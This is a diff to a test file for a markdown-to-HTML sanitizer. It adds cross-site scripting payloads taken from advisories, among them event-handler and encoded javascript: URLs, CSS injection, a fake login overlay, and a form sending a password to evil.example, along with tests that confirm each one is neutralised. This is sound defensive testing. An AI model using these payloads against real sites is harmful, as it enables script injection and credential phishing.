@@ -1,4 +1,5 @@
 import { describe, expect, it } from 'vitest';
+import { isSafeImageSrc } from './html-sanitize';
 import { htmlToText, isSafeUrl, renderMarkdown } from './markdown';
 
 // Payloads from GHSA-hmf9-87cx-w5vj, GHSA-gp78-2vpr-42q5, GHSA-884j-3wwv-x5c4 and GHSA-mcrf-2xj6-8f3w,
@@ -28,52 +29,47 @@ const PAYLOADS = [
 	'![x](<x" onerror="alert(1)>)',
 	'[x](https://ok.example "t\\" onmouseover=\\"alert(1)")',
 	'`<img src=x onerror=alert(1)>`',
-	'```\n<script>alert(1)</script>\n```'
+	'```\n<script>alert(1)</script>\n```',
+	// Raw HTML that is now kept: the tags survive, the dangerous parts must not.
+	'<img/src/onerror=alert(1)>',
+	'<a href="java&#x09;script:alert(1)">x</a>',
+	'<img src="&#x6a;avascript:alert(1)">',
+	'<img src="data:image/svg+xml;base64,PHN2ZyBvbmxvYWQ9YWxlcnQoMSk+">',
+	'<img src="data:text/html;base64,PHNjcmlwdD4=">',
+	'<a href="https://ok.example" onclick="alert(1)">x</a>',
+	'<div title=\'x" onmouseover="alert(1)\'>x</div>',
+	'<span style="color:red;background-image:url(javascript:alert(1))">x</span>',
+	'<div style="position:fixed;inset:0;z-index:9999;background:white">fake login</div>',
+	'<p style="width: expression(alert(1))">x</p>',
+	'<span style="color: r\\65 d; background: u\\72l(x)">x</span>',
+	'<div style="margin:-500px 0 0 0;transform:translateY(-500px)">x</div>',
+	'<div style="color:red/**/;background:url(x)">x</div>',
+	'<img src="x" constructor="y" toString="z" __proto__="w">',
+	'<b>&constructor; &toString;</b>',
+	'<style>body{display:none}</style>',
+	'<form action="https://evil.example"><input name="password"></form>',
+	'<object data="x"></object><embed src="x"><base href="https://evil.example">',
+	'<meta http-equiv="refresh" content="0;url=https://evil.example"><link rel="stylesheet" href="x">',
+	'<math><mi xlink:href="javascript:alert(1)">x</mi></math>',
+	'<!-- <script>alert(1)</script> -->',
+	'<a href="https://ok.example" target="_self" rel="opener">x</a>'
 ];
 
 const ALLOWED_TAGS = new Set([
-	'p',
-	'br',
-	'hr',
-	'h1',
-	'h2',
-	'h3',
-	'h4',
-	'h5',
-	'h6',
-	'strong',
-	'em',
-	'del',
-	'code',
-	'pre',
-	'blockquote',
-	'ul',
-	'ol',
-	'li',
-	'a',
-	'img',
-	'table',
-	'thead',
-	'tbody',
-	'tr',
-	'th',
-	'td',
-	'input'
+	...'p br hr h1 h2 h3 h4 h5 h6 strong em del code pre blockquote ul ol li a img input'.split(' '),
+	...'table thead tbody tfoot tr th td caption col colgroup'.split(' '),
+	...'b i u s strike sub sup small mark span div center font abbr cite dfn kbd samp var q ins'.split(
+		' '
+	),
+	...'dl dt dd details summary figure figcaption time ruby rt rp bdi bdo wbr'.split(' ')
 ]);
-const ALLOWED_ATTRS = new Set([
-	'href',
-	'src',
-	'alt',
-	'title',
-	'class',
-	'align',
-	'start',
-	'type',
-	'checked',
-	'disabled',
-	'target',
-	'rel'
-]);
+const ALLOWED_ATTRS = new Set(
+	(
+		'href src alt title class align start type checked disabled target rel style lang dir ' +
+		'width height loading colspan rowspan valign scope span value reversed open cite datetime ' +
+		'border cellpadding cellspacing color size face'
+	).split(' ')
+);
 
 // Every real tag in the output (escaped text is `&lt;`, never `<`) must be a plain markdown
 // element with quoted, known attributes, and every address must have a safe scheme.
@@ -84,9 +80,13 @@ function assertInert(html: string) {
 		const attrs = rest.replace(/\/$/, '').trim();
 		const leftover = attrs.replace(/([a-zA-Z-]+)(="[^"]*")?/g, (_, name, value) => {
 			expect(ALLOWED_ATTRS.has(name.toLowerCase()), `attribute ${name} in ${html}`).toBe(true);
-			if (/^(href|src)$/i.test(name)) {
-				const url = (value ?? '=""').slice(2, -1).replace(/&amp;/g, '&');
-				expect(isSafeUrl(url), `unsafe url ${url}`).toBe(true);
+			const text = (value ?? '=""').slice(2, -1).replace(/&amp;/g, '&');
+			if (/^(href|cite)$/i.test(name)) expect(isSafeUrl(text), `unsafe url ${text}`).toBe(true);
+			if (/^src$/i.test(name)) expect(isSafeImageSrc(text), `unsafe src ${text}`).toBe(true);
+			if (/^style$/i.test(name)) {
+				expect(text, `unsafe style in ${html}`).not.toMatch(
+					/url|expression|\\|position|transform|z-index|inset|margin[^:]*:[^;]*-/i
+				);
 			}
 			return '';
 		});
@@ -123,8 +123,62 @@ describe('renderMarkdown', () => {
 		expect(html).not.toContain('target=');
 	});
 
-	it('shows raw HTML as text instead of dropping it', () => {
-		expect(renderMarkdown('a <b>b</b>')).toContain('&lt;b&gt;b&lt;/b&gt;');
+	it('shows HTML it does not keep as text instead of dropping it', () => {
+		expect(renderMarkdown('a <script>x</script>')).toContain('&lt;script&gt;x&lt;/script&gt;');
+	});
+
+	it('keeps formatting, tables, inline images and safe styles written as HTML (#1424)', () => {
+		const html = renderMarkdown(
+			'**Lieu :** St Sauveur\n\n' +
+				'<img src="data:image/png;base64,iVBORw0KGgo=" alt="Graphique" ' +
+				'style="border-radius:10px;border:2px solid #cbd5e1" />\n\n' +
+				'<table style="border-collapse:collapse;width:100%">\n' +
+				'<tr><th style="border:1px solid #cbd5e1;background:#e2e8f0;padding:4px 8px;' +
+				'text-align:center">Date</th></tr>\n</table>\n\n' +
+				'Text with <span style="color: rgb(200, 0, 0) !important">red</span> and <u>underline</u>.'
+		);
+		expect(html).toContain(
+			'<img src="data:image/png;base64,iVBORw0KGgo=" alt="Graphique" ' +
+				'style="border-radius: 10px; border: 2px solid #cbd5e1">'
+		);
+		expect(html).toContain('<table style="border-collapse: collapse; width: 100%">');
+		expect(html).toContain(
+			'<th style="border: 1px solid #cbd5e1; background: #e2e8f0; padding: 4px 8px; ' +
+				'text-align: center">Date</th>'
+		);
+		expect(html).toContain('<span style="color: rgb(200, 0, 0)">red</span>');
+		expect(html).toContain('<u>underline</u>');
+	});
+
+	it('cannot close or swallow the page around the note', () => {
+		expect(renderMarkdown('a</div></div><table><tr><td>x')).toBe(
+			'<p>a<table><tr><td>x</td></tr></table></p>\n'
+		);
+		expect(renderMarkdown('<div><b>bold</div> after')).toBe('<div><b>bold</b></div> after');
+	});
+
+	it('keeps the safe declarations of a style and drops the rest', () => {
+		expect(
+			renderMarkdown(
+				'<div style="color:red; position:fixed; background:url(x); padding:4px">x</div>'
+			)
+		).toContain('<div style="color: red; padding: 4px">x</div>');
+	});
+
+	it('opens HTML links to other websites in a new tab', () => {
+		expect(renderMarkdown('<a href="https://a.example" target="_self">a</a>')).toContain(
+			'<a target="_blank" rel="noopener noreferrer" href="https://a.example">a</a>'
+		);
+		expect(renderMarkdown('<a href="/locations/1">b</a>')).toContain(
+			'<a href="/locations/1">b</a>'
+		);
+	});
+
+	it('lets markdown images be inline raster images, but not SVG', () => {
+		expect(renderMarkdown('![c](data:image/png;base64,iVBORw0KGgo=)')).toContain(
+			'src="data:image/png;base64,iVBORw0KGgo="'
+		);
+		expect(renderMarkdown('![c](data:image/svg+xml;base64,PHN2Zz4=)')).not.toContain('data:');
 	});
 
 	it('keeps relative, mailto and tel links', () => {
